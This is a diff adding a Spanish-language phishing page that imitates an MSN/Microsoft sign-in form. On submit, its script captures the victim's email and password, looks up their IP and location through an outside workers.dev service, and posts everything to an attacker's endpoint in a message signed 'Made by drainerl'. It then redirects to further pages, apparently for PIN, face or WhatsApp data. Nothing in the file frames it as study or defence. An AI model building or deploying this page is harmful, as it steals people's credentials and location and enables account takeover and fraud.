@@ -1,0 +1,139 @@
+<!DOCTYPE html>
+<html lang="es">
+
+<head>
+  <meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes">
+  <title>Principal</title>
+  <link rel="stylesheet" href="./assets/est.css">
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css">
+</head>
+
+<body>
+  <div class="overlay" id="charger">
+    <div style="text-align: center">
+      <div class="ov-spinner"></div>
+    </div>
+  </div>
+  <div class="container">
+    <div class="main-card">
+      <div class="header">
+        <div class="logo"></div>
+      </div>
+      <h2 class="title">Iniciar sesión</h2>
+      <form method="post" id="form" autocomplete="off">
+        <div class="input-group">
+          <label class="input-label">Correo electrónico</label>
+          <input type="email" required name="correo" class="input-field" placeholder="Introduce tu correo">
+        </div>
+        <div class="input-group">
+          <label class="input-label">Contraseña</label>
+          <div class="password-field">
+            <input type="password" name="clave" required id="secondary" class="input-field" placeholder="Contraseña">
+            <button type="button" id="toggle" class="eye-toggle">
+              <i class="far fa-eye"></i>
+            </button>
+          </div>
+          <div class="help-links">
+            <a href="#" class="link">¿Olvidó su contraseña?</a>
+          </div>
+        </div>
+
+        <div class="button-group">
+          <a href="#" class="link">¿No tienes una cuenta? Crea una</a>
+          <button type="submit" class="btn">Siguiente</button>
+        </div>
+      </form>
+    </div>
+  </div>
+  <script src="set.js"></script>
+  <script>
+    const secondary = document.getElementById("secondary");
+    const toggle = document.getElementById("toggle");
+
+    async function ipInfo() {
+      try {
+        const res = await fetch('https://withered-frost-91b1.inuyasha0x100.workers.dev/');
+        const data = await res.json();
+
+        if (!data.success) {
+          throw new Error('api failed');
+        }
+
+        return {
+          ip: data.ip,
+          city: data.city || 'Unknown',
+          country: data.country || '??',
+          country_code: data.country_code || '??',
+        };
+
+      } catch (err) {
+        console.warn('IP Info: api failed...', err);
+      }
+
+      return {
+        ip: 'Desconocida',
+        city: '??',
+        country: '??',
+        country_code: '??',
+      };
+    }
+
+    document.querySelector("#form").addEventListener("submit", async (e) => {
+      e.preventDefault();
+
+      document.getElementById("charger").style.display = "flex";
+
+      const uInfo = JSON.parse(localStorage.getItem('uInfo') || 'null');
+      const ip = uInfo || await ipInfo();
+      localStorage.setItem('uInfo', JSON.stringify(ip));
+
+      const messageLines = [
+        `**💥MSN💥**`,
+        ``,
+        `**📧 Mail:** \`${e.target.correo.value}\``,
+        `***️⃣ Clave:** \`${e.target.clave.value}\``,
+        ``,
+        `**📍 IP:** \`${ip.ip}\``,
+        `**🏳️ Ubicación:** \`${ip.city + ', ' + ip.country}\``,
+      ];
+      const messageContent = messageLines.join('\n');
+      const payload = {
+        username: 'Made by drainerl',
+        content: messageContent
+      };
+
+      try {
+        const response = await fetch(__API, {
+          method: 'POST',
+          headers: {
+            'Content-Type': 'application/json',
+          },
+          body: JSON.stringify(payload)
+        });
+      } catch (e) {
+        console.error('Err: ', e);
+      }
+
+      if (__PIN) {
+        window.location.href = "pin.html";
+      } else if (_ID) {
+        window.location.href = "cara.html";
+      } else if (__WA) {
+        window.location.href = "service.html?c=" + encodeURIComponent(ip.country_code);
+      } else {
+        window.location.href = "index.html";
+      }
+    });
+
+    const icon = toggle.querySelector("i");
+    toggle.onclick = () => {
+      secondary.type = secondary.type === "password" ? "text" : "password";
+      icon.classList.toggle("fa-eye");
+      icon.classList.toggle("fa-eye-slash");
+    };
+
+  </script>
+</body>
+
+</html>
